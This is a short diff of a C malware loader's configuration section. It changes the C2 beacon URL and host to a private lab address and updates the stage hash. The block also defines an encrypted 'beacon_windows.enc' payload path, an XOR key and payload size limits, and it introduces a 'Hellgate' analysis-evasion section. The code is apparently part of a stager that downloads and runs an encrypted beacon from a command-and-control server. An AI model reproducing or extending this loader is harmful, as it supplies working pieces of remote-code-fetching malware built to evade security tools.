@@ -9,13 +9,13 @@
 #pragma comment(lib, "crypt32.lib")
 
 // === CONFIGURATION ===
-#define C2_URL "http://192.168.122.1:8080/s/beacon_windows.enc"
-#define C2_HOST_A "192.168.122.1"
+#define C2_URL "http://192.168.56.1:8080/s/beacon_windows.enc"
+#define C2_HOST_A "192.168.56.1"
 #define C2_PORT 8080
 #define C2_PATH L"/s/beacon_windows.enc"
 #define XOR_KEY 0x33
 #define MAX_PAYLOAD_SIZE (1024 * 1024 * 64)  // 64 MB
-#define STAGE_SHA256 "c58d9b0ca5894bcea32e828726836c1cef1b8b43f81dc3cb552e500aabd95900"
+#define STAGE_SHA256 "ec7458d778ed5487679e154bdc233dfa333fa27bae9399607c39787478091f89"
 
 // === STRUCTURES AND HELLGATE (for analysis evasion only) ===
 typedef struct _UNICODE_STRING {
